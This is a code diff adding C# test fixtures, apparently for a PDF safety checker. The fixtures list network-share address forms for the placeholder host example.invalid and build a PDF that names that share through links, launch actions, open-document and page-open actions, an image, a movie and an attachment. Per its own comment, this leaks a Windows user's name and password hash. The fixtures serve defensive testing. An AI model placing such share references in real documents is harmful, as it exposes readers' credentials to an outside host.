@@ -228,6 +228,53 @@ internal static class UnsafeFeatureFixtures
         return pdf.Build();
     }
 
+    // ─── Network shares ────────────────────────────────────────────────────
+
+    /// <summary>
+    /// Ways to write the address of a file on a network share (#2707). Windows signs in to a share when it
+    /// opens a file there, so looking is enough to give away the user's name and a password hash.
+    /// </summary>
+    public static readonly string[] ShareAddresses =
+    [
+        @"\\example.invalid\share\file",
+        "//example.invalid/share/file",
+        @"\\example.invalid@80\share\file", // over the web (WebDAV)
+        @"\\?\UNC\example.invalid\share\file",
+        "file://example.invalid/share/file",
+        "file://///example.invalid/share/file",
+        "smb://example.invalid/share/file",
+    ];
+
+    /// <summary>
+    /// The share's address everywhere a PDF can name a file. The page's links come first, then what a
+    /// reader might load or do on opening the document or turning the page.
+    /// </summary>
+    public static byte[] NamesAShare(string address)
+    {
+        var text = address.Replace(@"\", @"\\");
+        var file = LocalFile(text);
+        var pdf = new Pdf(text);
+        string[] links =
+        [
+            $"/S /URI /URI ({text})",
+            $"/S /GoToR /F {file} /D [0 /Fit]",
+            $"/S /GoToE /F {file} /D [0 /Fit] /T << /R /C /N (inner.pdf) >>",
+            $"/S /Launch /F {file}",
+            $"/S /Launch /Win << /F ({text}) /O (open) >>",
+        ];
+        for (var i = 0; i < links.Length; i++)
+            pdf.Annotate($"<< /Type /Annot /Subtype /Link /Rect [72 {600 - 40 * i} 272 {630 - 40 * i}] /A << {links[i]} >> >>");
+
+        pdf.Annotate($"<< /Type /Annot /Subtype /Movie /Rect [300 400 500 550] /Movie << /F {file} >> /A true >>");
+        pdf.MoreContent = pdf.AddStream($"/F {file}", "q Q");
+        pdf.XObject = pdf.AddStream("/Type /XObject /Subtype /Image /Width 1 /Height 1 /ColorSpace /DeviceGray "
+            + $"/BitsPerComponent 8 /F {file}", "\0");
+        var attachment = pdf.Add($"<< /Type /Filespec /F ({text}) /UF ({text}) /EF << /F {pdf.AddStream("/Type /EmbeddedFile", "attached")} >> >>");
+        pdf.Catalog = $"/OpenAction << /S /GoToR /F {file} /D [0 /Fit] >> /Names << /EmbeddedFiles << /Names [(a) {attachment}] >> >>";
+        pdf.FirstPage = $"/AA << /O << /S /ImportData /F {file} >> /C << /S /SubmitForm /F {file} >> >>";
+        return pdf.Build();
+    }
+
     // ─── Hidden content ────────────────────────────────────────────────────
 
     /// <summary>In <see cref="HiddenContent"/>, what does not appear on paper.</summary>
